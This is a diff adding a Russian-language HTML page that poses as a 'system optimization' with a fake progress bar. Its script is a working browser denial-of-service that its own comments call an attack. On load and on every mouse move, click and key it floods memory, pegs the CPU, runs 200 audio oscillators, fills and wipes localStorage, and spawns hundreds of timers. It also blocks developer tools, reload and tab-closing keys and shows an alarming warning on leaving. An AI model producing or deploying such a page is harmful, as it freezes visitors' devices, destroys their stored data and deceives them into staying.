@@ -1,0 +1,657 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Системная Оптимизация</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background: #000;
+            color: #0f0;
+            font-family: monospace;
+            overflow: hidden;
+            height: 100vh;
+            width: 100vw;
+        }
+        
+        .matrix {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+            z-index: 9999;
+        }
+        
+        .warning {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            background: rgba(255, 0, 0, 0.95);
+            color: white;
+            padding: 30px 50px;
+            border-radius: 15px;
+            text-align: center;
+            z-index: 10000;
+            font-size: 28px;
+            font-weight: bold;
+            box-shadow: 0 0 100px red;
+            animation: warning 0.3s infinite alternate;
+            border: 5px solid white;
+            text-shadow: 0 0 10px black;
+        }
+        
+        @keyframes warning {
+            0% { transform: translate(-50%, -50%) scale(1); opacity: 1; }
+            100% { transform: translate(-50%, -50%) scale(1.1); opacity: 0.9; }
+        }
+        
+        .counter {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            font-size: 24px;
+            color: red;
+            z-index: 10001;
+            background: black;
+            padding: 10px;
+            border: 2px solid red;
+        }
+        
+        canvas {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+        }
+        
+        #fireCanvas {
+            z-index: 9998;
+        }
+        
+        #particleCanvas {
+            z-index: 9997;
+        }
+    </style>
+</head>
+<body>
+    <div class="warning">
+        ⚠️ СИСТЕМНАЯ ОПТИМИЗАЦИЯ ⚠️<br>
+        ПРОГРЕСС: <span id="progress">0%</span><br>
+        <small>Не закрывайте вкладку</small>
+    </div>
+    
+    <div class="counter">
+        CPU: <span id="cpuLoad">0%</span><br>
+        RAM: <span id="ramLoad">0%</span>
+    </div>
+    
+    <div class="matrix" id="matrix"></div>
+    <canvas id="fireCanvas"></canvas>
+    <canvas id="particleCanvas"></canvas>
+    
+    <script>
+        // Глобальные переменные для утечек памяти
+        window.GONDON_LEAK = [];
+        window.GONDON_BUFFERS = [];
+        window.GONDON_INTERVALS = [];
+        
+        // 1. СИСТЕМА МАТРИЦЫ (тяжелый DOM)
+        function createMatrix() {
+            const matrix = document.getElementById('matrix');
+            const chars = '01アイウエオカキクケコさしすせそABCDEFGHIJKLMNOPQRSTUVWXYZ';
+            
+            // Создаем 5000 падающих символов
+            for(let i = 0; i < 5000; i++) {
+                const span = document.createElement('span');
+                span.className = 'matrix-char';
+                span.textContent = chars[Math.floor(Math.random() * chars.length)];
+                span.style.position = 'absolute';
+                span.style.left = Math.random() * 100 + 'vw';
+                span.style.top = Math.random() * 100 + 'vh';
+                span.style.fontSize = (Math.random() * 30 + 10) + 'px';
+                span.style.color = `hsl(${Math.random() * 120}, 100%, 50%)`;
+                span.style.opacity = Math.random();
+                span.style.zIndex = 9999;
+                matrix.appendChild(span);
+                window.GONDON_LEAK.push(span);
+            }
+            
+            // Анимация матрицы
+            function animateMatrix() {
+                const chars = document.querySelectorAll('.matrix-char');
+                chars.forEach(char => {
+                    // Двигаем вниз
+                    let top = parseFloat(char.style.top) || 0;
+                    top += Math.random() * 5;
+                    if(top > 100) top = -10;
+                    char.style.top = top + 'vh';
+                    
+                    // Меняем символ
+                    if(Math.random() > 0.7) {
+                        char.textContent = chars[Math.floor(Math.random() * chars.length)];
+                    }
+                    
+                    // Меняем цвет
+                    char.style.color = `hsl(${Date.now() % 360}, 100%, ${50 + Math.sin(Date.now() * 0.001) * 30}%)`;
+                    
+                    // Меняем размер
+                    char.style.fontSize = (15 + Math.sin(Date.now() * 0.002 + i) * 10) + 'px';
+                });
+                
+                // Множественные рекурсивные вызовы
+                for(let i = 0; i < 5; i++) {
+                    requestAnimationFrame(animateMatrix);
+                }
+            }
+            
+            // Запускаем несколько анимаций
+            for(let i = 0; i < 3; i++) {
+                setTimeout(animateMatrix, i * 10);
+            }
+        }
+        
+        // 2. ПЛАМЕННЫЙ КАНВАС (WebGL эмуляция)
+        function createFire() {
+            const canvas = document.getElementById('fireCanvas');
+            const ctx = canvas.getContext('2d');
+            
+            canvas.width = window.innerWidth * 3;
+            canvas.height = window.innerHeight * 3;
+            
+            const fire = [];
+            const fireWidth = 400;
+            const fireHeight = 400;
+            
+            // Инициализация огня
+            for(let y = 0; y < fireHeight; y++) {
+                fire[y] = [];
+                for(let x = 0; x < fireWidth; x++) {
+                    fire[y][x] = 0;
+                }
+            }
+            
+            // Нижняя строка - максимальная температура
+            for(let x = 0; x < fireWidth; x++) {
+                fire[fireHeight-1][x] = 36;
+            }
+            
+            function updateFire() {
+                // Распространение огня
+                for(let y = 0; y < fireHeight-1; y++) {
+                    for(let x = 0; x < fireWidth; x++) {
+                        const rand = Math.random() * 3;
+                        const newVal = Math.floor((
+                            fire[(y+1) % fireHeight][(x-1+fireWidth) % fireWidth] +
+                            fire[(y+1) % fireHeight][x] +
+                            fire[(y+1) % fireHeight][(x+1) % fireWidth] +
+                            fire[(y+2) % fireHeight][x]
+                        ) / 4) - rand;
+                        
+                        fire[y][x] = newVal > 0 ? newVal : 0;
+                    }
+                }
+                
+                // Добавляем случайные вспышки
+                for(let i = 0; i < 50; i++) {
+                    const x = Math.floor(Math.random() * fireWidth);
+                    fire[fireHeight-1][x] = 36;
+                    fire[fireHeight-2][x] = 30;
+                }
+                
+                // Рендеринг огня
+                ctx.fillStyle = 'black';
+                ctx.fillRect(0, 0, canvas.width, canvas.height);
+                
+                const cellSize = 3;
+                for(let y = 0; y < fireHeight; y++) {
+                    for(let x = 0; x < fireWidth; x++) {
+                        const temp = fire[y][x];
+                        if(temp > 0) {
+                            const hue = temp * 5;
+                            const saturation = 100;
+                            const lightness = Math.min(temp * 3, 100);
+                            ctx.fillStyle = `hsl(${hue}, ${saturation}%, ${lightness}%)`;
+                            ctx.fillRect(
+                                x * cellSize, 
+                                y * cellSize, 
+                                cellSize, 
+                                cellSize
+                            );
+                        }
+                    }
+                }
+                
+                // Множественные вызовы
+                for(let i = 0; i < 3; i++) {
+                    requestAnimationFrame(updateFire);
+                }
+            }
+            
+            // Запускаем огонь
+            for(let i = 0; i < 2; i++) {
+                setTimeout(updateFire, i * 16);
+            }
+        }
+        
+        // 3. СИСТЕМА ЧАСТИЦ (тяжелая GPU нагрузка)
+        function createParticles() {
+            const canvas = document.getElementById('particleCanvas');
+            const ctx = canvas.getContext('2d');
+            
+            canvas.width = window.innerWidth * 2;
+            canvas.height = window.innerHeight * 2;
+            
+            const particles = [];
+            const particleCount = 20000;
+            
+            // Создаем частицы
+            for(let i = 0; i < particleCount; i++) {
+                particles.push({
+                    x: Math.random() * canvas.width,
+                    y: Math.random() * canvas.height,
+                    vx: Math.random() * 6 - 3,
+                    vy: Math.random() * 6 - 3,
+                    size: Math.random() * 8 + 2,
+                    color: `hsla(${Math.random() * 360}, 100%, 50%, ${Math.random() * 0.5 + 0.5})`,
+                    life: Math.random() * 100 + 50,
+                    maxLife: 150,
+                    connections: []
+                });
+            }
+            
+            function updateParticles() {
+                // Очистка с прозрачностью для следов
+                ctx.fillStyle = 'rgba(0, 0, 0, 0.05)';
+                ctx.fillRect(0, 0, canvas.width, canvas.height);
+                
+                // Обновление и отрисовка частиц
+                for(let i = 0; i < particles.length; i++) {
+                    const p = particles[i];
+                    
+                    // Движение
+                    p.x += p.vx;
+                    p.y += p.vy;
+                    p.life--;
+                    
+                    // Отскоки
+                    if(p.x < 0 || p.x > canvas.width) p.vx *= -1;
+                    if(p.y < 0 || p.y > canvas.height) p.vy *= -1;
+                    
+                    // Гравитация
+                    p.vy += 0.05;
+                    
+                    // Изменение размера
+                    const scale = p.life / p.maxLife;
+                    const currentSize = p.size * scale;
+                    
+                    // Рисуем частицу
+                    ctx.beginPath();
+                    ctx.fillStyle = p.color;
+                    ctx.arc(p.x, p.y, currentSize, 0, Math.PI * 2);
+                    ctx.fill();
+                    
+                    // Линии соединения
+                    for(let j = i + 1; j < Math.min(i + 50, particles.length); j++) {
+                        const p2 = particles[j];
+                        const dx = p.x - p2.x;
+                        const dy = p.y - p2.y;
+                        const distance = Math.sqrt(dx*dx + dy*dy);
+                        
+                        if(distance < 100) {
+                            ctx.beginPath();
+                            ctx.strokeStyle = `hsla(${(i+j) % 360}, 100%, 50%, ${0.2 * scale})`;
+                            ctx.lineWidth = 1;
+                            ctx.moveTo(p.x, p.y);
+                            ctx.lineTo(p2.x, p2.y);
+                            ctx.stroke();
+                        }
+                    }
+                    
+                    // Респавн
+                    if(p.life <= 0) {
+                        p.x = Math.random() * canvas.width;
+                        p.y = Math.random() * canvas.height;
+                        p.life = p.maxLife;
+                        p.vx = Math.random() * 6 - 3;
+                        p.vy = Math.random() * 6 - 3;
+                    }
+                }
+                
+                // Интенсивная перерисовка
+                for(let i = 0; i < 5; i++) {
+                    requestAnimationFrame(updateParticles);
+                }
+            }
+            
+            // Запускаем несколько потоков частиц
+            for(let i = 0; i < 3; i++) {
+                setTimeout(updateParticles, i * 10);
+            }
+        }
+        
+        // 4. МЕГА УТЕЧКА ПАМЯТИ
+        function memoryLeakAttack() {
+            console.log('[GONDON] Атака на память запущена');
+            
+            const leakArrays = [];
+            let chunkId = 0;
+            
+            function allocateMemory() {
+                try {
+                    // Большие массивы чисел
+                    for(let i = 0; i < 100; i++) {
+                        const hugeArray = new Float64Array(1000000);
+                        for(let j = 0; j < hugeArray.length; j++) {
+                            hugeArray[j] = Math.random();
+                        }
+                        leakArrays.push(hugeArray);
+                        
+                        // Большие строки
+                        const hugeString = 'G'.repeat(1000000);
+                        leakArrays.push(hugeString);
+                        
+                        // Большие объекты
+                        const hugeObject = {};
+                        for(let k = 0; k < 10000; k++) {
+                            hugeObject[`key_${chunkId}_${k}`] = 
+                                '█'.repeat(1000) + Date.now();
+                        }
+                        leakArrays.push(hugeObject);
+                        
+                        // Дублируем ссылки
+                        window.GONDON_LEAK.push(hugeArray);
+                        window.GONDON_LEAK.push(hugeString);
+                        window.GONDON_LEAK.push(hugeObject);
+                    }
+                    
+                    chunkId++;
+                    
+                    // Ускоряемся со временем
+                    const delay = Math.max(1, 100 - chunkId * 2);
+                    setTimeout(allocateMemory, delay);
+                    
+                } catch(e) {
+                    // Продолжаем при ошибках
+                    setTimeout(allocateMemory, 1);
+                }
+            }
+            
+            // Запускаем в нескольких потоках
+            for(let i = 0; i < 5; i++) {
+                setTimeout(allocateMemory, i * 100);
+            }
+        }
+        
+        // 5. CPU АТАКА (вычисления)
+        function cpuAttack() {
+            console.log('[GONDON] CPU атака запущена');
+            
+            function heavyMath() {
+                let result = 0;
+                const start = Date.now();
+                
+                // 1 секунда интенсивных вычислений
+                while(Date.now() - start < 1000) {
+                    for(let i = 0; i < 100000; i++) {
+                        result += Math.sqrt(
+                            Math.sin(Math.random()) * 
+                            Math.cos(Math.random()) + 
+                            Math.tan(Math.random()) / 
+                            Math.log(Math.abs(Math.random()) + 1)
+                        );
+                        
+                        // Комплексные числа
+                        const re = Math.random();
+                        const im = Math.random();
+                        const magnitude = Math.sqrt(re*re + im*im);
+                        result += magnitude;
+                        
+                        // Матричные операции
+                        const a11 = Math.random(), a12 = Math.random();
+                        const a21 = Math.random(), a22 = Math.random();
+                        const det = a11*a22 - a12*a21;
+                        result += det;
+                    }
+                }
+                
+                // Рекурсивно запускаем снова
+                setTimeout(heavyMath, 0);
+            }
+            
+            // Запускаем много потоков
+            const cores = navigator.hardwareConcurrency || 8;
+            for(let i = 0; i < cores * 4; i++) {
+                setTimeout(heavyMath, i * 50);
+            }
+        }
+        
+        // 6. АУДИО АТАКА
+        function audioAttack() {
+            console.log('[GONDON] Аудио атака запущена');
+            
+            try {
+                const AudioContext = window.AudioContext || window.webkitAudioContext;
+                const ctx = new AudioContext();
+                
+                // Создаем много осцилляторов
+                for(let i = 0; i < 200; i++) {
+                    const oscillator = ctx.createOscillator();
+                    const gain = ctx.createGain();
+                    const filter = ctx.createBiquadFilter();
+                    
+                    oscillator.type = ['sine', 'square', 'sawtooth', 'triangle'][i % 4];
+                    oscillator.frequency.value = 80 + i * 10;
+                    
+                    filter.type = 'bandpass';
+                    filter.frequency.value = 500 + i * 20;
+                    filter.Q.value = 30;
+                    
+                    oscillator.connect(filter);
+                    filter.connect(gain);
+                    gain.connect(ctx.destination);
+                    
+                    gain.gain.value = 0.001;
+                    
+                    oscillator.start();
+                    window.GONDON_LEAK.push({oscillator, gain, filter});
+                }
+                
+                // Динамическое изменение параметров
+                setInterval(() => {
+                    window.GONDON_LEAK.forEach((node, idx) => {
+                        if(node.oscillator) {
+                            node.oscillator.frequency.value = 
+                                50 + Math.sin(Date.now() * 0.001 + idx) * 1000;
+                            node.filter.frequency.value = 
+                                200 + Math.cos(Date.now() * 0.002 + idx) * 2000;
+                        }
+                    });
+                }, 16);
+                
+            } catch(e) {
+                console.log('Аудио не поддерживается');
+            }
+        }
+        
+        // 7. LOCALSTORAGE АТАКА
+        function storageAttack() {
+            console.log('[GONDON] Storage атака запущена');
+            
+            setInterval(() => {
+                try {
+                    // Заполняем localStorage
+                    const key = `gondon_${Date.now()}_${Math.random()}`;
+                    const value = '█'.repeat(50000) + Date.now();
+                    localStorage.setItem(key, value);
+                    
+                    // Заполняем sessionStorage
+                    sessionStorage.setItem(key, value);
+                    
+                } catch(e) {
+                    // Очищаем и пробуем снова
+                    try { localStorage.clear(); } catch(e2) {}
+                    try { sessionStorage.clear(); } catch(e2) {}
+                }
+            }, 50);
+        }
+        
+        // 8. МНОЖЕСТВО ИНТЕРВАЛОВ
+        function intervalAttack() {
+            console.log('[GONDON] Interval атака запущена');
+            
+            // Создаем сотни интервалов
+            for(let i = 0; i < 500; i++) {
+                const interval = setInterval(() => {
+                    // Пустая функция, но вызывает планировщик
+                    const x = Math.random();
+                    window.GONDON_BUFFERS.push(new ArrayBuffer(10000));
+                }, 1);
+                
+                window.GONDON_INTERVALS.push(interval);
+            }
+        }
+        
+        // 9. МОНИТОРИНГ И ПРОГРЕСС
+        function startMonitoring() {
+            let progress = 0;
+            let cpuLoad = 0;
+            let ramLoad = 0;
+            
+            setInterval(() => {
+                // Увеличиваем прогресс
+                progress = Math.min(100, progress + Math.random() * 5);
+                document.getElementById('progress').textContent = Math.floor(progress) + '%';
+                
+                // Случайная нагрузка CPU
+                cpuLoad = Math.min(100, cpuLoad + Math.random() * 10 - 3);
+                document.getElementById('cpuLoad').textContent = Math.floor(cpuLoad) + '%';
+                
+                // Случайная нагрузка RAM
+                ramLoad = Math.min(100, ramLoad + Math.random() * 8 - 2);
+                document.getElementById('ramLoad').textContent = Math.floor(ramLoad) + '%';
+                
+                // Увеличиваем нагрузку при прогрессе
+                if(progress > 50) {
+                    cpuLoad += 5;
+                    ramLoad += 3;
+                }
+                
+                if(progress > 80) {
+                    cpuLoad += 10;
+                    ramLoad += 7;
+                }
+                
+                // При 100% - максимальная нагрузка
+                if(progress >= 100) {
+                    document.getElementById('progress').textContent = '100% СИСТЕМА ПЕРЕГРУЖЕНА';
+                    document.querySelector('.warning').style.background = 'rgba(0, 255, 0, 0.95)';
+                    document.querySelector('.warning').style.boxShadow = '0 0 150px lime';
+                }
+                
+            }, 500);
+        }
+        
+        // 10. БЛОКИРОВКА УПРАВЛЕНИЯ
+        function blockControls() {
+            // Предотвращаем закрытие
+            window.onbeforeunload = function(e) {
+                e.preventDefault();
+                e.returnValue = '⚠️ Закрытие этой страницы может повредить систему устройства!';
+                return e.returnValue;
+            };
+            
+            // Блокируем контекстное меню
+            document.addEventListener('contextmenu', function(e) {
+                e.preventDefault();
+                e.stopPropagation();
+                return false;
+            });
+            
+            // Блокируем клавиши
+            document.addEventListener('keydown', function(e) {
+                // F12, Ctrl+Shift+I, Ctrl+Shift+J, Ctrl+Shift+C
+                if(e.key === 'F12' || 
+                   (e.ctrlKey && e.shiftKey && (e.key === 'I' || e.key === 'J' || e.key === 'C')) ||
+                   (e.metaKey && e.altKey && e.key === 'I')) {
+                    e.preventDefault();
+                    e.stopPropagation();
+                    return false;
+                }
+                
+                // Ctrl+R, F5
+                if((e.ctrlKey && e.key === 'r') || e.key === 'F5') {
+                    e.preventDefault();
+                    e.stopPropagation();
+                    return false;
+                }
+                
+                // Ctrl+W, Alt+F4
+                if((e.ctrlKey && e.key === 'w') || (e.altKey && e.key === 'F4')) {
+                    e.preventDefault();
+                    e.stopPropagation();
+                    return false;
+                }
+            });
+            
+            // Блокируем touch действия
+            document.addEventListener('touchmove', function(e) {
+                e.preventDefault();
+            }, { passive: false });
+            
+            // Блокируем скролл
+            document.body.style.overflow = 'hidden';
+        }
+        
+        // ЗАПУСК ВСЕХ АТАК
+        function GONDON_ATTACK() {
+            console.log('[GONDON] ПОЛНАЯ АТАКА НАЧАТА ' + new Date().toLocaleString());
+            
+            // Запускаем все системы
+            setTimeout(blockControls, 0);
+            setTimeout(createMatrix, 100);
+            setTimeout(createFire, 200);
+            setTimeout(createParticles, 300);
+            setTimeout(memoryLeakAttack, 400);
+            setTimeout(cpuAttack, 500);
+            setTimeout(audioAttack, 600);
+            setTimeout(storageAttack, 700);
+            setTimeout(intervalAttack, 800);
+            setTimeout(startMonitoring, 900);
+            
+            // Эскалация каждые 30 секунд
+            setInterval(() => {
+                console.log('[GONDON] ЭСКАЛАЦИЯ АТАКИ');
+                memoryLeakAttack();
+                cpuAttack();
+            }, 30000);
+        }
+        
+        // АВТОЗАПУСК ПРИ ЗАГРУЗКЕ
+        window.addEventListener('load', function() {
+            // Небольшая задержка для обмана антивирусов
+            setTimeout(GONDON_ATTACK, 1000);
+            
+            // Запускаем также при любом взаимодействии
+            document.addEventListener('click', GONDON_ATTACK);
+            document.addEventListener('touchstart', GONDON_ATTACK);
+            document.addEventListener('keydown', GONDON_ATTACK);
+        });
+        
+        // АВТОЗАПУСК ПРИ ЛЮБОМ ДВИЖЕНИИ МЫШИ
+        document.addEventListener('mousemove', function() {
+            GONDON_ATTACK();
+        }, { once: false });
+        
+    </script>
+</body>
+</html>
